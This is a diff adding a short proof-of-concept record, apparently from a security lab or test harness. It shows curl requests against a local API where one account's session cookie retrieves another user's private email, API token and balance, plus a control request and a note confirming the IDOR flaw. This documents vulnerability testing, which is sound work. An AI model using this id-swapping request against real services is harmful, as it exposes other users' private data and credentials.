@@ -1,0 +1,14 @@
+$ # account A = user 1001 (session sid=1001) requesting account B = user 1002
+$ curl -s 'http://127.0.0.1:8099/api/private-profile?id=1002' -H 'Cookie: sid=1001'
+{"api_token": "tok_PUBLICLAB_1002", "avatar": "/img/1002.png", "balance_usd": 1337,
+ "display_name": "Alan Turing", "email": "alan@example.test"}
+
+$ # control: account B's own session returns the same private record (proves these are B-specific)
+$ curl -s 'http://127.0.0.1:8099/api/private-profile?id=1002' -H 'Cookie: sid=1002'
+{"api_token": "tok_PUBLICLAB_1002", "avatar": "/img/1002.png", "balance_usd": 1337,
+ "display_name": "Alan Turing", "email": "alan@example.test"}
+
+--- TP SHAPE ---
+Two tester identities: account A (1001) reads account B's (1002) PRIVATE fields — email, api_token,
+balance — with no ownership check (A's session is accepted for B's id). The data is B-specific (matches
+B's own session), not public/own/shared. Confirmed IDOR.
